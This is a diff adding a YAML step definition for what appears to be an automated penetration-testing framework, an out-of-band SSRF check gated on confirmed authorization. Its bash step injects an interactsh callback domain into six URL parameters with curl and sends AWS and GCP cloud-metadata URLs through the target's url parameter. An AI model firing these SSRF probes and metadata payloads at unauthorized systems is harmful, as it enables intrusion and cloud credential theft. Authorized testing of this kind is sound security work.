@@ -1,0 +1,86 @@
+id: ssrf-oast-check
+match:
+  goal_type: [exploit]
+  asset_type: [service, app, web, endpoint]
+  prior_state:
+    - target-authorization-confirmed
+    - has_url
+notes: "Out-of-band SSRF check for authorized {url}: starts one interactsh-client session with -json, -n 1 and a 30-second cap, reads the generated correlation domain from the client log, and injects it into a fixed six-parameter list (url, uri, dest, redirect, next, image). Two cloud-metadata targets (169.254.169.254 and the GCP metadata host) are sent through the url parameter. Every request is capped at 15 seconds. oast_callback=confirmed is printed only when the interaction log holds a matching record; a missing callback prints oast_callback=none and is a negative fact, never a finding."
+steps:
+  - tool: bash
+    params:
+      command: |
+        missing=""
+        for b in interactsh-client curl jq; do
+          if command -v "$b" >/dev/null 2>&1; then echo "tool_$b=present"; else echo "tool_$b=absent"; missing=1; fi
+        done
+        if [ -n "$missing" ]; then echo 'ssrf_skipped=binary-absent'; fi
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: true
+    transport: local
+  - tool: bash
+    params:
+      command: |
+        set -- '{url}' '{task_id}'
+        url="$1"
+        tid="$2"
+        if ! command -v interactsh-client >/dev/null 2>&1 || ! command -v curl >/dev/null 2>&1; then
+          echo 'ssrf_skipped=binary-absent'
+          exit 0
+        fi
+        out="/tmp/forge-oast-$tid.jsonl"
+        log="/tmp/forge-oast-$tid.log"
+        rm -f "$out" "$log"
+        timeout 30 interactsh-client -json -n 1 -o "$out" >"$log" 2>&1 &
+        oast_pid=$!
+        re='[a-z0-9]{20}\.oast\.[a-z0-9.-]+'
+        corr=""
+        i=0
+        while [ "$i" -lt 10 ] && [ -z "$corr" ]; do
+          sleep 1
+          corr=$(grep -oE "$re" "$log" 2>/dev/null | head -n 1)
+          i=$((i+1))
+        done
+        if [ -z "$corr" ]; then
+          echo 'oast_correlation=none'
+          echo 'oast_callback=none'
+          kill "$oast_pid" 2>/dev/null
+          wait "$oast_pid" 2>/dev/null
+          rm -f "$out" "$log"
+          exit 0
+        fi
+        echo "oast_correlation=$corr"
+        for p in url uri dest redirect next image; do
+          code=$(curl -sS -m 15 -o /dev/null -w '%{http_code}' "$url?$p=http://$corr/" 2>/dev/null || echo 000)
+          echo "oast_probe=$p status=$code"
+        done
+        code=$(curl -sS -m 15 -o /dev/null -w '%{http_code}' "$url?url=http://169.254.169.254/latest/meta-data/" 2>/dev/null || echo 000)
+        echo "oast_metadata_target=aws-imdsv1 status=$code"
+        code=$(curl -sS -m 15 -o /dev/null -w '%{http_code}' "$url?url=http://metadata.google.internal/computeMetadata/v1/" 2>/dev/null || echo 000)
+        echo "oast_metadata_target=gcp status=$code"
+        if grep -q '"full-id"' "$out" 2>/dev/null; then
+          echo 'oast_callback=confirmed'
+        else
+          echo 'oast_callback=none'
+        fi
+        kill "$oast_pid" 2>/dev/null
+        wait "$oast_pid" 2>/dev/null
+        rm -f "$out" "$log"
+    needs_llm: false
+    timeout_seconds: 240
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Read the OAST result for {url}. oast_callback=confirmed proves that a probed parameter reached the interaction server; a metadata target that returned a non-000 status is a metadata-reachability candidate, not proof of a credential leak. Do not follow the callback URL and do not read or dump metadata bodies without a new authorized objective; record only the correlation id, the parameter name and the status codes.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
+    transport: local
+noise: 3
+entry: ssrf
+produces: [data]
+reversible: true
+preconditions: [target-authorization-confirmed]
